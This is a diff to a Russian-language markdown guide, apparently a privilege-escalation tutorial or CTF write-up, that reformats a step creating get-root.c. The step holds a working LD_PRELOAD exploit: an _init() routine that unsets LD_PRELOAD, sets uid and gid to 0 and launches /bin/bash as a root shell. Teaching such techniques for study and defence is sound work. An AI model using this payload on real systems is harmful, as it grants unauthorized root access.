@@ -267,14 +267,16 @@ cd /tmp
 И теперь создаём файл:
 
 ```bash
-echo "#include <stdio.h> 
-#include <sys/types.h> 
+echo "#include <stdio.h>
+#include <sys/types.h>
 #include <stdlib.h>
-void _init() { 
-unsetenv("LD_PRELOAD"); 
-setgid(0); 
-setuid(0); 
-system("/bin/bash"); 
+#include <unistd.h>
+
+void _init() {
+    unsetenv("LD_PRELOAD");
+    setgid(0);
+    setuid(0);
+    system("/bin/bash");
 }" > get-root.c
 ```
 
